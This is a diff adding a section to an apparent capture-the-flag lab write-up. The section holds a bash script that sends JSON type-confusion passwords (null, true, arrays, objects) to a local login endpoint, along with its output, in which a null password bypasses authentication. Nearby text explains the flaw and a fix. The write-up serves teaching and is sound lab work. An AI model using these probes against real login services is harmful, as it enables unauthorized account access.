@@ -132,6 +132,41 @@ $ python3 solves/s24_authbypass.py
 
 **Why it works:** The check compares a possibly-missing stored password with attacker input without first requiring that both exist and are strings. A fix: reject non-string input (`isinstance(pw, str)`), skip accounts without local passwords, and compare password **hashes** with a constant-time function.
 
+### Kali terminal solution
+
+The same lab challenge solved from a Kali Linux terminal with standard tools (verified: the script below is run by `run_all.py` and must print the flag, see `RESULTS.md`).
+
+<!-- BEGIN demo-kali s24 -->
+_File: `challenges/web/scripts/lab/solves/s24_authbypass.sh` (run from `solves/`)_
+
+```bash
+#!/usr/bin/env bash
+# 24 Auth bypass from a Kali terminal: JSON can send types a form can't; try null/true/0/[]/{} as the password.
+set -eu            # (no pipefail: `cmd | head` would abort on SIGPIPE)
+U=http://localhost:5000/auth/login
+for pw in '"admin"' null true 0 '[]' '{}' '""'; do
+  printf '%-8s -> %s\n' "$pw" "$(curl -s -H 'Content-Type: application/json' -d "{\"username\":\"admin\",\"password\":$pw}" $U | head -c 120)"
+done | tee /tmp/wk/w24
+echo "[+] FLAG: $(grep -ao 'FLAG{[^}]*}' /tmp/wk/w24 | head -1)"
+```
+<!-- END demo-kali s24 -->
+
+Output of the verified run:
+
+<!-- BEGIN demo-kali-output s24 -->
+```text
+$ bash solves/s24_authbypass.sh
+"admin"  -> {"error":"invalid credentials"}
+null     -> {"logged_in":"admin","message":"FLAG{null_equals_null}"}
+true     -> {"error":"invalid credentials"}
+0        -> {"error":"invalid credentials"}
+[]       -> {"error":"invalid credentials"}
+{}       -> {"error":"invalid credentials"}
+""       -> {"error":"invalid credentials"}
+[+] FLAG: FLAG{null_equals_null}
+```
+<!-- END demo-kali-output s24 -->
+
 ## Troubleshooting and advanced approaches
 
 ### Common mistakes and dead ends
